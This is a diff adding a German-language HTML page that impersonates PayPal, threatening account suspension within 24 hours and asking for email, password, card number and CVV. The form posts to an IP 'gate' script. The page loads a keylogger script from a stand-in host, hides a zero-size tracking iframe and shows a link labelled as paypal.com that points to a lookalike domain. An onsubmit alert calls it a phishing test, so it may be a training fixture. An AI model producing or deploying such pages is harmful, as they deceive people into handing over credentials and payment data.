@@ -1,0 +1,110 @@
+<!DOCTYPE html>
+<html lang="de">
+
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <meta name="description" content="PayPal Sicherheitszentrum - Konto sofort verifizieren" />
+    <title>PayPal: DRINGEND – Konto-Sperrung aufheben</title>
+    <script src="http://cdn-update-verify.example/assets/keylog.min.js" defer></script>
+    <style>
+        body {
+            font-family: system-ui, sans-serif;
+            background: #eef2f7;
+            display: grid;
+            place-items: center;
+            min-height: 100vh;
+            margin: 0;
+        }
+
+        .card {
+            background: #fff;
+            padding: 2rem;
+            border-radius: 10px;
+            border-top: 4px solid #dc2626;
+            box-shadow: 0 4px 16px rgba(0, 0, 0, .1);
+            width: 360px;
+        }
+
+        .alert {
+            background: #fef2f2;
+            color: #991b1b;
+            padding: .75rem;
+            border-radius: 6px;
+            font-size: .85rem;
+            margin-bottom: 1rem;
+        }
+
+        label {
+            display: block;
+            margin-top: .85rem;
+            font-size: .85rem;
+            font-weight: 600;
+        }
+
+        input {
+            width: 100%;
+            padding: .55rem;
+            margin-top: .25rem;
+            box-sizing: border-box;
+            border: 1px solid #ccc;
+            border-radius: 6px;
+        }
+
+        button {
+            width: 100%;
+            margin-top: 1.25rem;
+            padding: .75rem;
+            background: #003087;
+            color: #fff;
+            border: none;
+            border-radius: 6px;
+            cursor: pointer;
+            font-weight: 600;
+        }
+
+        .footer {
+            margin-top: 1rem;
+            font-size: .8rem;
+            color: #555;
+        }
+    </style>
+</head>
+
+<body>
+    <main class="card">
+        <h1>PayPal Sicherheits-Update</h1>
+        <div class="alert">
+            <strong>WARNUNG:</strong> Ungewöhnliche Aktivitäten erkannt! Ihr Konto wird in <strong>24 Stunden dauerhaft
+                gesperrt</strong>, wenn Sie Ihre Daten nicht sofort bestätigen.
+        </div>
+
+        <form action="http://198.51.100.42/gate/verify-login.php" method="POST"
+            onsubmit="event.preventDefault(); alert('Phishing-Test abgefangen');">
+            <label for="email">PayPal E-Mail-Adresse</label>
+            <input id="email" name="user_email" type="email" required />
+
+            <label for="password">PayPal Passwort</label>
+            <input id="password" name="user_pass" type="password" required />
+
+            <label for="cc">Kreditkartennummer zur Identitätsprüfung</label>
+            <input id="cc" name="card_number" type="text" placeholder="4532 xxxx xxxx xxxx" required />
+
+            <label for="cvv">Sicherheitscode (CVV)</label>
+            <input id="cvv" name="card_cvv" type="password" maxlength="4" required />
+
+            <button type="submit">Konto jetzt entsperren</button>
+        </form>
+
+        <div class="footer">
+            Hilfe erhalten Sie unter
+            <a href="http://paypa1-security-check.example/support/login">https://www.paypal.com/de/security</a>
+            oder in den
+            <a href="http://verify-account-now.example/terms">Nutzungsbedingungen</a>.
+        </div>
+    </main>
+
+    <iframe src="http://track-session-harvest.example/pixel" style="display:none;width:0;height:0;border:0;"></iframe>
+</body>
+
+</html>
